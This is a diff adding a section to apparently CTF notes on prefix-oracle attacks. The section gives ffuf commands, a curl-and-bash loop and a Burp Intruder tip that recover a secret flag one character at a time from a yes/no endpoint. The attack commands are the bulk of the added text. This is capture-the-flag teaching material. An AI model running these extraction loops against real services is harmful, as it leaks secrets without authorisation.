@@ -19,6 +19,25 @@ python scripts/leak/prefix_oracle.py "$T/check" --post 'code={}' --true-text 'Ye
 Options: `--true-status`, `--true-text`, `--false-text`, `--charset` (`flag` default =
 `a-z0-9{}_`, `hex`, `printable`), `--start`, `--stop '}'`, `-c COOKIE`.
 
+## Exploit with standard tools
+**ffuf, one character per round**: the hit is the next char; add it to the URL and run again.
+```bash
+printf '%s\n' {a..z} {0..9} _ '}' > cs.txt                     # the charset
+ffuf -u "$T/oracle?prefix=flag{FUZZ" -w cs.txt -mc 200          # yes = 200
+ffuf -u "$T/check?guess=flag{aFUZZ" -w cs.txt -mr 'correct'     # yes = text on the page
+ffuf -u "$T/check" -d 'code=flag{FUZZ' -H 'Content-Type: application/x-www-form-urlencoded' -w cs.txt -mr 'Yes'
+```
+Yes = a **length**? Run once with `-mc all`, see the "no" size, then `-fs <that size>`.
+
+**curl + bash loop**, all rounds at once (`-g` stops curl from reading `{` `}` as globs):
+```bash
+s='flag{'; while [[ $s != *'}' ]]; do for c in {a..z} {0..9} _ '}'; do
+  [ "$(curl -sg -o /dev/null -w '%{http_code}' "$T/oracle?prefix=$s$c")" = 200 ] && { s=$s$c; echo "$s"; break; }
+done; done
+```
+Text oracle: replace the test with `curl -sg "$T/check?guess=$s$c" | grep -q correct`.
+**Burp Intruder** works too (one attack per round, payload = the charset, sort by status/length).
+
 ## Variants
 | Oracle type | Use |
 |---|---|
